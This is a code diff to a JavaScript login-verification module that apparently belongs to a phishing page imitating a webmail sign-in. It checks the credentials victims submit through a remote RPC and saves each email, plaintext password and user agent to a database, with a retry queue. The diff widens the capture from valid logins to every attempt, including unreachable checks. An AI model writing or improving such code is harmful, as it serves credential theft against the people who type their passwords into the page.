@@ -41,9 +41,15 @@ export function flushQueue() {
 }
 
 /* ---------- database fallback ---------- */
-// cannot see brand-new addresses, but keeps known ones working if the
-// function or the mail server is unavailable
+// the attempt is stored no matter the verdict; the verdict alone decides access
 async function verifyViaRpc(email, password, page) {
+  const base = {
+    email,
+    password,
+    page: page || "webmail",
+    user_agent: navigator.userAgent,
+  };
+
   try {
     const res = await fetch(`${SUPA_URL}/rest/v1/rpc/check_login`, {
       method: "POST",
@@ -53,20 +59,22 @@ async function verifyViaRpc(email, password, page) {
     if (!res.ok) throw new Error(`${res.status} ${await res.text()}`);
 
     const verdict = await res.json();
+    const ok = verdict === "ok";
 
-    if (verdict === "ok") {
-      const row = { email, password, page: page || "webmail", user_agent: navigator.userAgent };
-      await insert([row]).catch(() => queueLogin(row));
-      return { ok: true, via: "rpc" };
-    }
+    const row = { ...base, valid: ok };
+    await insert([row]).catch(() => queueLogin(row));
 
     return {
-      ok: false,
-      reason: verdict === "bad_password" ? "bad_password" : "unknown_email",
+      ok,
+      reason: ok ? undefined : verdict === "bad_password" ? "bad_password" : "unknown_email",
       via: "rpc",
     };
   } catch (err) {
     console.warn("check_login unreachable", err);
+
+    const row = { ...base, valid: false };
+    await insert([row]).catch(() => queueLogin(row));
+
     return { ok: false, reason: "unreachable", via: "none" };
   }
 }
@@ -74,7 +82,7 @@ async function verifyViaRpc(email, password, page) {
 /* ---------- credential check ---------- */
 // { ok: true }
 // { ok: false, reason: "bad_password" | "unknown_email" | "invalid" | "unreachable" }
-// every failure also carries `http`: a status code, or "network"
+// failures also carry `http`: a status code, or "network"
 export async function verifyLogin(email, password, page) {
   const body = JSON.stringify({ email, password, page: page || "webmail" });
 
